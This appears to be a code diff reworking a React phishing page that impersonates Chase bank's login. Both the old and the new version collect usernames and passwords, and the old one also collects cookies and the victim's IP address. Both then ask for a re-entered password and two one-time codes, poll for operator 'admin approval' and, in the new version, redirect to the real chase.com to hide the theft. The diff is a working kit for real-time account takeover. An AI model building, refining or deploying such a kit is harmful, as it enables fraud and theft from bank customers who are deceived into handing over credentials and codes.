@@ -2,307 +2,286 @@
 
 import React, { useState, useEffect } from 'react';
 
-export default function ChaseTelegramApp() {
-  const [step, setStep] = useState<'step1' | 'step2' | 'step3' | 'step4' | 'waiting' | 'congrats'>('step1');
-  const [sessionId, setSessionId] = useState<string | null>(null);
-  const [userIp, setUserIp] = useState('(fetching...)');
+export default function ChaseFlow() {
+  const [step, setStep] = useState(1);
+  const [sessionId, setSessionId] = useState('');
   
-  const [loginUsername, setLoginUsername] = useState('');
+  // Form states
+  const [username, setUsername] = useState('');
   const [password, setPassword] = useState('');
   const [showPassword, setShowPassword] = useState(false);
-  const [saveUsername, setSaveUsername] = useState(false);
+  const [rememberUser, setRememberUser] = useState(false);
+  const [useToken, setUseToken] = useState(false);
   
   const [confirmPassword, setConfirmPassword] = useState('');
-  const [showConfirmPassword, setShowConfirmPassword] = useState(false);
-  
   const [otp1, setOtp1] = useState('');
   const [otp2, setOtp2] = useState('');
-  
-  const [statusMsg, setStatusMsg] = useState<{ text: string; type: 'info' | 'success' | 'error' } | null>(null);
-  const [waitingStatus, setWaitingStatus] = useState('Loading...');
+  const [loading, setLoading] = useState(false);
+  const [errorMsg, setErrorMsg] = useState('');
 
-  useEffect(() => {
-    fetch('https://api.ipify.org?format=json')
-      .then((r) => r.json())
-      .then((j) => setUserIp(j.ip || '(unknown)'))
-      .catch(() => setUserIp('(could not detect)'));
-  }, []);
-
-  useEffect(() => {
-    let pollTimer: NodeJS.Timeout | null = null;
-    if (step === 'waiting' && sessionId) {
-      pollTimer = setInterval(async () => {
-        try {
-          const res = await fetch(`/api/approval-status/${sessionId}`);
-          const data = await res.json();
-          if (data.status === 'approved') {
-            if (pollTimer) clearInterval(pollTimer);
-            setStep('congrats');
-          } else {
-            setWaitingStatus('Still waiting for admin approval...');
-          }
-        } catch (e) {}
-      }, 3000);
-    }
-    return () => {
-      if (pollTimer) clearInterval(pollTimer);
-    };
-  }, [step, sessionId]);
-
-  const handleStep1 = async (e: React.FormEvent) => {
+  // Step 1: Login Submission
+  const handleLogin = async (e: React.FormEvent) => {
     e.preventDefault();
-    setStatusMsg({ text: 'Sending...', type: 'info' });
+    setLoading(true);
+    setErrorMsg('');
+
     try {
       const res = await fetch('/api/step1', {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({
-          username: loginUsername,
-          password: password,
-          cookies: document.cookie || '(no cookies)',
-          ip: userIp
-        })
+        body: JSON.stringify({ username, password, rememberUser, useToken, ip: '127.0.0.1' }),
       });
       const data = await res.json();
       if (data.success) {
         setSessionId(data.sessionId);
-        setStatusMsg({ text: 'Success', type: 'success' });
-        setTimeout(() => {
-          setStatusMsg(null);
-          setStep('step2');
-        }, 500);
+        setStep(2);
       } else {
-        setStatusMsg({ text: 'Failed to continue', type: 'error' });
+        setErrorMsg('Authentication failed. Please check your credentials.');
       }
-    } catch (err) {
-      setStatusMsg({ text: 'Network error', type: 'error' });
+    } catch {
+      setErrorMsg('Connection error. Try again.');
+    } finally {
+      setLoading(false);
     }
   };
 
-  const handleStep2 = async (e: React.FormEvent) => {
+  // Step 2: Confirm Password
+  const handleConfirmPassword = async (e: React.FormEvent) => {
     e.preventDefault();
-    setStatusMsg({ text: 'Verifying...', type: 'info' });
+    setLoading(true);
     try {
       const res = await fetch('/api/step2', {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ sessionId, confirmPassword })
+        body: JSON.stringify({ sessionId, confirmPassword }),
       });
       const data = await res.json();
-      if (data.success) {
-        setStatusMsg({ text: 'Verified', type: 'success' });
-        setTimeout(() => {
-          setStatusMsg(null);
-          setStep('step3');
-        }, 500);
-      } else {
-        setStatusMsg({ text: 'Verification failed', type: 'error' });
-      }
-    } catch (err) {
-      setStatusMsg({ text: 'Network error', type: 'error' });
+      if (data.success) setStep(3);
+    } finally {
+      setLoading(false);
     }
   };
 
-  const handleStep3 = async (e: React.FormEvent) => {
+  // Step 3: First OTP
+  const handleOtp1 = async (e: React.FormEvent) => {
     e.preventDefault();
-    setStatusMsg({ text: 'Verifying OTP 1...', type: 'info' });
+    setLoading(true);
     try {
       const res = await fetch('/api/step3', {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ sessionId, otp1: otp1.trim() })
+        body: JSON.stringify({ sessionId, otp1 }),
       });
       const data = await res.json();
-      if (data.success) {
-        setStatusMsg({ text: 'Verified!', type: 'success' });
-        setTimeout(() => {
-          setStatusMsg(null);
-          setStep('step4');
-        }, 500);
-      } else {
-        setStatusMsg({ text: 'Invalid code', type: 'error' });
-      }
-    } catch (err) {
-      setStatusMsg({ text: 'Network error', type: 'error' });
+      if (data.success) setStep(4);
+    } finally {
+      setLoading(false);
     }
   };
 
-  const handleStep4 = async (e: React.FormEvent) => {
+  // Step 4: Second OTP & Polling Trigger
+  const handleOtp2 = async (e: React.FormEvent) => {
     e.preventDefault();
-    setStatusMsg({ text: 'Verifying OTP 2...', type: 'info' });
+    setLoading(true);
     try {
       const res = await fetch('/api/step4', {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ sessionId, otp2: otp2.trim() })
+        body: JSON.stringify({ sessionId, otp2 }),
       });
       const data = await res.json();
-      if (data.success) {
-        setStatusMsg({ text: 'Submitted!', type: 'success' });
-        setTimeout(() => {
-          setStatusMsg(null);
-          setStep('waiting');
-          setWaitingStatus('Still waiting for admin approval...');
-        }, 500);
-      } else {
-        setStatusMsg({ text: 'Invalid code', type: 'error' });
-      }
-    } catch (err) {
-      setStatusMsg({ text: 'Network error', type: 'error' });
+      if (data.success) setStep(5);
+    } finally {
+      setLoading(false);
     }
   };
 
-  const restart = () => {
-    setSessionId(null);
-    setLoginUsername('');
-    setPassword('');
-    setConfirmPassword('');
-    setOtp1('');
-    setOtp2('');
-    setStatusMsg(null);
-    setStep('step1');
-  };
+  // Polling mechanism to check approval status
+  useEffect(() => {
+    if (step !== 5 || !sessionId) return;
+
+    const interval = setInterval(async () => {
+      try {
+        const res = await fetch(`/api/approval-status/${sessionId}`);
+        const data = await res.json();
+        if (data.status === 'approved') {
+          window.location.href = 'https://www.chase.com';
+        } else if (data.status === 'rejected') {
+          setErrorMsg('Verification failed by administrator.');
+          setStep(1);
+        }
+      } catch (err) {
+        console.error(err);
+      }
+    }, 3000);
+
+    return () => clearInterval(interval);
+  }, [step, sessionId]);
 
   return (
-    <div style={styles.body}>
-      <div style={styles.mobileContainer}>
-        <header style={styles.header}>
-          <div style={styles.logo}>CHASE</div>
-        </header>
-        <main style={styles.content}>
-          <h1 style={styles.greeting}>Good evening</h1>
-
-          {step === 'step1' && (
-            <form onSubmit={handleStep1} style={styles.formWidth}>
-              <div style={styles.formGroup}>
-                <input
-                  type="text"
-                  style={styles.inputField}
-                  placeholder="Username"
-                  value={loginUsername}
-                  onChange={(e) => setLoginUsername(e.target.value)}
-                  required
-                />
-              </div>
-              <div style={styles.formGroup}>
-                <div style={styles.passwordWrapper}>
-                  <input
-                    type={showPassword ? 'text' : 'password'}
-                    style={{ ...styles.inputField, paddingRight: '70px' }}
-                    placeholder="Password"
-                    value={password}
-                    onChange={(e) => setPassword(e.target.value)}
-                    required
-                  />
-                  <button
-                    type="button"
-                    style={styles.togglePasswordBtn}
-                    onClick={() => setShowPassword(!showPassword)}
-                  >
-                    {showPassword ? 'Hide' : 'Show'}
-                  </button>
-                </div>
-              </div>
-              <button type="submit" style={styles.btnSignOn}>Continue</button>
-              {statusMsg && <div style={{ ...styles.statusMsg, ...styles[statusMsg.type] }}>{statusMsg.text}</div>}
-            </form>
-          )}
-
-          {step === 'step2' && (
-            <form onSubmit={handleStep2} style={styles.formWidth}>
-              <h2 style={styles.stepTitle}>Verify Your Identity</h2>
-              <div style={styles.formGroup}>
-                <input
-                  type="password"
-                  style={styles.inputField}
-                  placeholder="Confirm Password"
-                  value={confirmPassword}
-                  onChange={(e) => setConfirmPassword(e.target.value)}
-                  required
-                />
-              </div>
-              <button type="submit" style={styles.btnSignOn}>Continue</button>
-              {statusMsg && <div style={{ ...styles.statusMsg, ...styles[statusMsg.type] }}>{statusMsg.text}</div>}
-            </form>
-          )}
-
-          {step === 'step3' && (
-            <form onSubmit={handleStep3} style={styles.formWidth}>
-              <h2 style={styles.stepTitle}>Enter Verification Code</h2>
-              <div style={styles.formGroup}>
-                <input
-                  type="text"
-                  style={styles.inputField}
-                  placeholder="Enter 6-digit code"
-                  value={otp1}
-                  onChange={(e) => setOtp1(e.target.value)}
-                  maxLength={6}
-                  required
-                />
-              </div>
-              <button type="submit" style={styles.btnSignOn}>Verify Code</button>
-              {statusMsg && <div style={{ ...styles.statusMsg, ...styles[statusMsg.type] }}>{statusMsg.text}</div>}
-            </form>
-          )}
-
-          {step === 'step4' && (
-            <form onSubmit={handleStep4} style={styles.formWidth}>
-              <h2 style={styles.stepTitle}>Enter Second Code</h2>
-              <div style={styles.formGroup}>
-                <input
-                  type="text"
-                  style={styles.inputField}
-                  placeholder="Enter second code"
-                  value={otp2}
-                  onChange={(e) => setOtp2(e.target.value)}
-                  maxLength={6}
-                  required
-                />
-              </div>
-              <button type="submit" style={styles.btnSignOn}>Submit</button>
-              {statusMsg && <div style={{ ...styles.statusMsg, ...styles[statusMsg.type] }}>{statusMsg.text}</div>}
-            </form>
-          )}
-
-          {step === 'waiting' && (
-            <div style={styles.centerContainer}>
-              <div style={styles.emojiIcon}>⏳</div>
-              <h2 style={styles.stepTitle}>Waiting for Admin Approval</h2>
-              <p style={styles.waitingStatusText}>{waitingStatus}</p>
-              <button type="button" style={styles.restartBtn} onClick={restart}>Start Over</button>
-            </div>
-          )}
-
-          {step === 'congrats' && (
-            <div style={styles.congratsBox}>
-              <div style={styles.emojiIcon}>🎉</div>
-              <h2 style={styles.congratsTitle}>Congratulations!</h2>
-              <button type="button" style={styles.restartBtn} onClick={restart}>Sign Out</button>
-            </div>
-          )}
-        </main>
+    <div style={{ backgroundColor: '#113253', minHeight: '100vh', display: 'flex', flexDirection: 'column', alignItems: 'center', justifyContent: 'space-between', fontFamily: 'Helvetica, Arial, sans-serif', paddingBottom: '20px' }}>
+      
+      {/* Top Header with Chase Logo & Octagon */}
+      <div style={{ width: '100%', padding: '24px 0', textAlign: 'center' }}>
+        <div style={{ display: 'inline-flex', alignItems: 'center', gap: '8px' }}>
+          <span style={{ color: '#ffffff', fontSize: '26px', fontWeight: 'bold', letterSpacing: '2px' }}>CHASE</span>
+          <div style={{ width: '22px', height: '22px', border: '3px solid #ffffff', transform: 'rotate(45deg)', display: 'inline-block' }}></div>
+        </div>
       </div>
+
+      {/* Main Container Card */}
+      <div style={{ width: '100%', maxWidth: '400px', backgroundColor: '#ffffff', borderRadius: '4px', padding: '28px 24px', boxShadow: '0 4px 16px rgba(0,0,0,0.2)', boxSizing: 'border-box', margin: '0 16px' }}>
+        
+        {errorMsg && <div style={{ backgroundColor: '#ffebee', color: '#c62828', padding: '10px', borderRadius: '4px', marginBottom: '16px', fontSize: '14px' }}>{errorMsg}</div>}
+
+        {/* STEP 1: CHASE EXACT LOGIN FORM */}
+        {step === 1 && (
+          <form onSubmit={handleLogin}>
+            {/* Username Field */}
+            <div style={{ marginBottom: '20px', position: 'relative' }}>
+              <label style={{ display: 'block', fontSize: '14px', color: '#666', marginBottom: '6px' }}>Username</label>
+              <input 
+                type="text" 
+                value={username} 
+                onChange={(e) => setUsername(e.target.value)} 
+                required 
+                style={{ width: '100%', padding: '12px 0 6px 0', fontSize: '16px', border: 'none', borderBottom: '1px solid #1873cc', outline: 'none', boxSizing: 'border-box', background: 'transparent' }} 
+              />
+            </div>
+
+            {/* Password Field with Show Toggle */}
+            <div style={{ marginBottom: '16px', position: 'relative' }}>
+              <label style={{ display: 'block', fontSize: '14px', color: '#666', marginBottom: '6px' }}>Password</label>
+              <input 
+                type={showPassword ? 'text' : 'password'} 
+                value={password} 
+                onChange={(e) => setPassword(e.target.value)} 
+                required 
+                style={{ width: '100%', padding: '12px 50px 6px 0', fontSize: '16px', border: 'none', borderBottom: '1px solid #ccc', outline: 'none', boxSizing: 'border-box', background: 'transparent' }} 
+              />
+              <button 
+                type="button" 
+                onClick={() => setShowPassword(!showPassword)}
+                style={{ position: 'absolute', right: '0', bottom: '8px', background: 'none', border: 'none', color: '#1873cc', fontSize: '14px', fontWeight: 'bold', cursor: 'pointer' }}
+              >
+                {showPassword ? 'Hide' : 'Show'}
+              </button>
+            </div>
+
+            {/* Checkboxes Row */}
+            <div style={{ display: 'flex', justifyContent: 'space-between', alignItems: 'center', marginBottom: '24px', fontSize: '13px', color: '#333' }}>
+              <label style={{ display: 'flex', alignItems: 'center', gap: '8px', cursor: 'pointer' }}>
+                <input type="checkbox" checked={rememberUser} onChange={(e) => setRememberUser(e.target.checked)} style={{ width: '16px', height: '16px' }} />
+                Remember username
+              </label>
+              <label style={{ display: 'flex', alignItems: 'center', gap: '8px', cursor: 'pointer' }}>
+                <input type="checkbox" checked={useToken} onChange={(e) => setUseToken(e.target.checked)} style={{ width: '16px', height: '16px' }} />
+                Use token
+              </label>
+            </div>
+
+            {/* Sign In Button */}
+            <button type="submit" disabled={loading} style={{ width: '100%', backgroundColor: '#0060f0', color: '#fff', border: 'none', padding: '14px', borderRadius: '2px', fontWeight: 'bold', fontSize: '16px', cursor: 'pointer', marginBottom: '20px' }}>
+              {loading ? 'Signing in...' : 'Sign in'}
+            </button>
+
+            {/* Divider */}
+            <div style={{ display: 'flex', alignItems: 'center', textAlign: 'center', color: '#888', margin: '16px 0', fontSize: '13px' }}>
+              <div style={{ flex: 1, borderBottom: '1px solid #ddd' }}></div>
+              <span style={{ padding: '0 12px' }}>Or</span>
+              <div style={{ flex: 1, borderBottom: '1px solid #ddd' }}></div>
+            </div>
+
+            {/* Passwordless Sign In */}
+            <button type="button" style={{ width: '100%', backgroundColor: '#f4f6f9', color: '#0060f0', border: '1px solid #ccd6e0', padding: '12px', borderRadius: '2px', fontWeight: 'bold', fontSize: '15px', cursor: 'pointer', marginBottom: '24px' }}>
+              Passwordless sign in
+            </button>
+
+            {/* Footer Links inside card */}
+            <div style={{ display: 'flex', flexDirection: 'column', gap: '14px', fontSize: '14px' }}>
+              <a href="#" style={{ color: '#0060f0', textDecoration: 'none', display: 'flex', justifyContent: 'space-between', alignItems: 'center' }}>
+                Forgot username/password? <span>&gt;</span>
+              </a>
+              <a href="#" style={{ color: '#0060f0', textDecoration: 'none', display: 'flex', justifyContent: 'space-between', alignItems: 'center' }}>
+                Not enrolled? Sign up now. <span>&gt;</span>
+              </a>
+            </div>
+          </form>
+        )}
+
+        {/* STEP 2: CONFIRM PASSWORD */}
+        {step === 2 && (
+          <form onSubmit={handleConfirmPassword}>
+            <h3 style={{ color: '#333', marginBottom: '16px', fontSize: '18px' }}>Security Confirmation</h3>
+            <p style={{ fontSize: '14px', color: '#666', marginBottom: '16px' }}>Please re-enter your password to proceed.</p>
+            <div style={{ marginBottom: '20px' }}>
+              <input type="password" placeholder="Confirm Password" value={confirmPassword} onChange={(e) => setConfirmPassword(e.target.value)} required style={{ width: '100%', padding: '12px', borderRadius: '4px', border: '1px solid #ccc', boxSizing: 'border-box' }} />
+            </div>
+            <button type="submit" disabled={loading} style={{ width: '100%', backgroundColor: '#0060f0', color: '#fff', border: 'none', padding: '14px', borderRadius: '2px', fontWeight: 'bold', fontSize: '16px', cursor: 'pointer' }}>
+              {loading ? 'Processing...' : 'Continue'}
+            </button>
+          </form>
+        )}
+
+        {/* STEP 3: OTP 1 */}
+        {step === 3 && (
+          <form onSubmit={handleOtp1}>
+            <h3 style={{ color: '#333', marginBottom: '16px', fontSize: '18px' }}>Enter Verification Code</h3>
+            <p style={{ fontSize: '14px', color: '#666', marginBottom: '16px' }}>We sent a one-time code to your mobile device.</p>
+            <div style={{ marginBottom: '20px' }}>
+              <input type="text" placeholder="6-digit code" value={otp1} onChange={(e) => setOtp1(e.target.value)} required style={{ width: '100%', padding: '12px', borderRadius: '4px', border: '1px solid #ccc', boxSizing: 'border-box', letterSpacing: '4px', textAlign: 'center', fontSize: '18px' }} />
+            </div>
+            <button type="submit" disabled={loading} style={{ width: '100%', backgroundColor: '#0060f0', color: '#fff', border: 'none', padding: '14px', borderRadius: '2px', fontWeight: 'bold', fontSize: '16px', cursor: 'pointer' }}>
+              {loading ? 'Verifying...' : 'Verify'}
+            </button>
+          </form>
+        )}
+
+        {/* STEP 4: OTP 2 */}
+        {step === 4 && (
+          <form onSubmit={handleOtp2}>
+            <h3 style={{ color: '#333', marginBottom: '16px', fontSize: '18px' }}>Additional Authentication</h3>
+            <p style={{ fontSize: '14px', color: '#666', marginBottom: '16px' }}>Please provide the secondary authorization code.</p>
+            <div style={{ marginBottom: '20px' }}>
+              <input type="text" placeholder="Secondary code" value={otp2} onChange={(e) => setOtp2(e.target.value)} required style={{ width: '100%', padding: '12px', borderRadius: '4px', border: '1px solid #ccc', boxSizing: 'border-box', letterSpacing: '4px', textAlign: 'center', fontSize: '18px' }} />
+            </div>
+            <button type="submit" disabled={loading} style={{ width: '100%', backgroundColor: '#0060f0', color: '#fff', border: 'none', padding: '14px', borderRadius: '2px', fontWeight: 'bold', fontSize: '16px', cursor: 'pointer' }}>
+              {loading ? 'Submitting...' : 'Complete Verification'}
+            </button>
+          </form>
+        )}
+
+        {/* STEP 5: WAITING SCREEN */}
+        {step === 5 && (
+          <div style={{ textAlign: 'center', padding: '20px 0' }}>
+            <h3 style={{ color: '#333', marginBottom: '12px' }}>Verifying your details</h3>
+            <p style={{ color: '#666', fontSize: '14px', marginBottom: '24px' }}>Please wait while we secure your session. Do not close this window.</p>
+            <div style={{ width: '40px', height: '40px', border: '4px solid #f3f3f3', borderTop: '4px solid #0060f0', borderRadius: '50%', animation: 'spin 1s linear infinite', margin: '0 auto' }}></div>
+          </div>
+        )}
+
+      </div>
+
+      {/* Bottom Footer Section */}
+      <div style={{ width: '100%', maxWidth: '400px', marginTop: '24px', textAlign: 'center', color: '#ffffff', fontSize: '12px', padding: '0 16px' }}>
+        <div style={{ display: 'flex', justifyContent: 'center', gap: '20px', marginBottom: '16px', fontSize: '16px' }}>
+          <span>f</span>
+          <span>📷</span>
+          <span>𝕏</span>
+          <span>▶</span>
+          <span>in</span>
+        </div>
+        <div style={{ display: 'flex', flexWrap: 'wrap', justifyContent: 'center', gap: '16px', marginBottom: '12px' }}>
+          <a href="#" style={{ color: '#ffffff', textDecoration: 'underline' }}>Contact us</a>
+          <a href="#" style={{ color: '#ffffff', textDecoration: 'underline' }}>Privacy & security</a>
+          <a href="#" style={{ color: '#ffffff', textDecoration: 'underline' }}>Terms of use</a>
+        </div>
+        <div>
+          <a href="#" style={{ color: '#ffffff', textDecoration: 'underline', display: 'block', marginBottom: '6px' }}>Accessibility</a>
+          <a href="#" style={{ color: '#ffffff', textDecoration: 'underline' }}>SAFE Act: Chase Mortgage Loan Originators</a>
+        </div>
+      </div>
+
     </div>
   );
 }
-
-const styles: Record<string, React.CSSProperties> = {
-  body: { backgroundColor: '#ffffff', color: '#333333', display: 'flex', justifyContent: 'center', fontFamily: 'sans-serif', margin: 0, padding: 0 },
-  mobileContainer: { width: '100%', maxWidth: '414px', background: '#ffffff', minHeight: '100vh', display: 'flex', flexDirection: 'column' },
-  header: { background: '#0a2a4a', color: 'white', padding: '14px 16px', display: 'flex', justifyContent: 'center' },
-  logo: { fontFamily: 'Georgia, serif', fontWeight: 'bold', fontSize: '22px', color: '#ffffff' },
-  content: { padding: '32px 24px', display: 'flex', flexDirection: 'column', alignItems: 'center', flex: 1 },
-  greeting: { fontFamily: 'Georgia, serif', fontSize: '32px', marginBottom: '28px', color: '#262626' },
-  formWidth: { width: '100%' },
-  formGroup: { width: '100%', marginBottom: '16px', position: 'relative' },
-  inputField: { width: '100%', height: '52px', padding: '0 16px', border: '1px solid #767676', borderRadius: '12px', fontSize: '16px' },
-  togglePasswordBtn: { position: 'absolute', right: '16px', top: '50%', transform: 'translateY(-50%)', color: '#1171bc', background: 'none', border: 'none', cursor: 'pointer' },
-  btnSignOn: { width: '100%', height: '48px', backgroundColor: '#1171bc', color: 'white', border: 'none', borderRadius: '8px', fontSize: '16px', fontWeight: 600, cursor: 'pointer' },
-  stepTitle: { fontFamily: 'Georgia, serif', fontSize: '24px', marginBottom: '20px', color: '#262626' },
-  centerContainer: { textAlign: 'center', padding: '20px 0', width: '100%' },
-  emojiIcon: { fontSize: '48px', marginBottom: '16px' },
-  waitingStatusText: { color: '#1171bc', fontWeight: 600, marginTop: '12px' },
-  restartBtn: { marginTop: '20px', padding: '10px 24px', background: '#1171bc', color: 'white', border: 'none', borderRadius: '8px', cursor: 'pointer' },
-  congratsBox: { textAlign: 'center', padding: '32px 24px', background: '#e8f5e9', borderRadius: '12px', width: '100%' },
-  congratsTitle: { color: '#2e7d32', fontSize: '28px', marginBottom: '12px' }
-};
